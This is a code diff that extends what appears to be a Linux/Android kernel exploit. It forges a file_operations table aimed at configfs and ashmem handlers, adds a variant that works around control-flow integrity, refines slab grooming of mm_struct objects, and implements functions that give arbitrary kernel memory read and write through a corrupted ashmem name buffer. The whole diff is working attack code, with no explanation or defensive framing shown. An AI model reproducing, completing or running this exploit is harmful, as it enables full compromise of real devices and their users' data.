@@ -729,10 +729,17 @@ void put_fake_fops_table(unsigned char *p, size_t off) {
   put64(p, off + FOPS_OWNER_OFF, 0);
   put64(p, off + FOPS_LLSEEK_OFF,
         fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);
+#ifdef CONFIGFS_READ_FILE_CFI
+  put64(p, off + FOPS_READ_OFF, text_addr(CONFIGFS_READ_FILE_CFI));
+  put64(p, off + FOPS_WRITE_OFF, text_addr(CONFIGFS_WRITE_BIN_FILE_CFI));
+  put64(p, off + FOPS_READ_ITER_OFF, 0);
+  put64(p, off + FOPS_WRITE_ITER_OFF, 0);
+#else
   put64(p, off + FOPS_READ_OFF, 0);
   put64(p, off + FOPS_WRITE_OFF, 0);
   put64(p, off + FOPS_READ_ITER_OFF, text_addr(CONFIGFS_READ_ITER));
   put64(p, off + FOPS_WRITE_ITER_OFF, text_addr(CONFIGFS_BIN_WRITE_ITER));
+#endif
   put64(p, off + FOPS_IOCTL_OFF, text_addr(ASHMEM_IOCTL));
   put64(p, off + FOPS_COMPAT_IOCTL_OFF, text_addr(ASHMEM_COMPAT_IOCTL));
   put64(p, off + FOPS_MMAP_OFF, text_addr(ASHMEM_MMAP));
@@ -1188,6 +1195,7 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
   size_t *counts = calloc(max_groups, sizeof(*counts));
   int *fds = malloc(max_groups * batch * sizeof(*fds));
   unsigned char *seen = calloc(max_groups * batch, sizeof(*seen));
+  uint16_t *offsets = calloc(max_groups * batch, sizeof(*offsets));
   int *opaque = malloc(opaque_capacity * sizeof(*opaque));
   size_t opaque_count = 0;
   size_t group_count = 0;
@@ -1196,7 +1204,7 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
   unsigned long chosen_attempt = 0;
   int result = 0;
 
-  if (!bases || !counts || !fds || !seen || !opaque) {
+  if (!bases || !counts || !fds || !seen || !offsets || !opaque) {
     SYSCHK(-1);
   }
   for (size_t i = 0; i < max_groups * batch; ++i) {
@@ -1228,7 +1236,7 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
       continue;
     }
     base = mm & ~(ORDER3_SIZE - 1);
-    slot = (mm - base) / MM_STRUCT_SZ;
+    uint16_t offset = (uint16_t)(mm - base);
     if (controlled_mm_zone_of(base) == CONTROLLED_MM_DMA32) {
       size_t refs = S918_DMA32_SKIP_SLABS * batch;
 
@@ -1260,9 +1268,24 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
               "base=%016zx hint=%d\n",
               attempt, group, base, hint_hit);
     }
-    if (group == max_groups || slot >= batch) {
+    if (group == max_groups) {
       SYSCHK(close(fd));
       continue;
+    }
+    slot = batch;
+    for (size_t j = 0; j < counts[group]; ++j) {
+      if (offsets[group * batch + j] == offset) {
+        slot = j;
+        break;
+      }
+    }
+    if (slot == batch) {
+      slot = counts[group];
+      if (slot >= batch) {
+        SYSCHK(close(fd));
+        continue;
+      }
+      offsets[group * batch + slot] = offset;
     }
     if (seen[group * batch + slot]) {
       SYSCHK(close(fd));
@@ -1315,6 +1338,7 @@ static int collect_controlled_mm_group(size_t cpu_count, uintptr_t *base_out,
                group_count, S918_PAGE_SCAN_MAX);
   }
   free(opaque);
+  free(offsets);
   free(seen);
   free(fds);
   free(counts);
@@ -2580,6 +2604,82 @@ uintptr_t prepare_good_kernel_page(int payload_mode) {
   return 0;
 }
 
+#ifdef CONFIGFS_READ_FILE_CFI
+ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t len) {
+  unsigned char blob[128];
+  memset(blob, 0, sizeof(blob));
+  put64(blob, CFG_BIN_BUFFER_OFF - ASHMEM_NAME_PREFIX_LEN, target);
+  put32(blob, CFG_BIN_BUFFER_SIZE_OFF - ASHMEM_NAME_PREFIX_LEN, len);
+  put32(blob, CFG_CB_MAX_SIZE_OFF - ASHMEM_NAME_PREFIX_LEN, 0);
+  errno = 0;
+  int set_ret = try_set_ashmem_name_blob(fd, blob, sizeof(blob));
+  int set_errno = errno;
+  if (set_ret != 0) {
+    errno = set_errno;
+    return -1;
+  }
+
+  errno = 0;
+  ssize_t wr = pwrite(fd, data, len, 0);
+  return wr;
+}
+
+ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len) {
+  (void)fd;
+  int read_fd = open(ashmem_path, O_RDWR | O_CLOEXEC);
+  if (read_fd < 0)
+    return -1;
+
+  unsigned char blob[128];
+  memset(blob, 0, sizeof(blob));
+  memset(blob, 1, CFG_PAGE_OFF - ASHMEM_NAME_PREFIX_LEN);
+  put64(blob, CFG_PAGE_OFF - ASHMEM_NAME_PREFIX_LEN, target);
+  put32(blob, CFG_NEEDS_READ_FILL_OFF - ASHMEM_NAME_PREFIX_LEN, 0);
+  errno = 0;
+  int set_ret = try_set_ashmem_name_blob(read_fd, blob, sizeof(blob));
+  int set_errno = errno;
+  if (set_ret != 0) {
+    close(read_fd);
+    errno = set_errno;
+    return -1;
+  }
+
+  int target_has_zero = 0;
+  for (size_t i = 0; i < sizeof(target); i++) {
+    if (((target >> (i * 8)) & 0xff) == 0) {
+      target_has_zero = 1;
+      break;
+    }
+  }
+  if (!target_has_zero) {
+    char name_check[ASHMEM_NAME_LEN];
+    memset(name_check, 0, sizeof(name_check));
+    if (ioctl(read_fd, ASHMEM_GET_NAME, name_check) != 0) {
+      int saved = errno;
+      close(read_fd);
+      errno = saved;
+      return -1;
+    }
+    uintptr_t page_check = 0;
+    memcpy(&page_check, name_check +
+           (CFG_PAGE_OFF - ASHMEM_NAME_PREFIX_LEN), sizeof(page_check));
+    if (page_check != target) {
+      pr_warning("configfs read state mismatch target=%016zx page=%016zx\n",
+                 target, page_check);
+      close(read_fd);
+      errno = EFAULT;
+      return -1;
+    }
+  }
+
+  errno = 0;
+  ssize_t ret = read(read_fd, data, len);
+  int saved = errno;
+  close(read_fd);
+  errno = saved;
+  return ret;
+}
+#else
 ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t len) {
   unsigned char blob[128];
   const uintptr_t write_align = 0x01000000ULL;
@@ -2699,6 +2799,7 @@ ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len) {
   ssize_t rd = pread(fd, data, len, pos);
   return rd;
 }
+#endif
 
 int is_direct_ptr(uintptr_t value) {
   return value >= DIRECT_MAP_BASE && value < DIRECT_MAP_END;
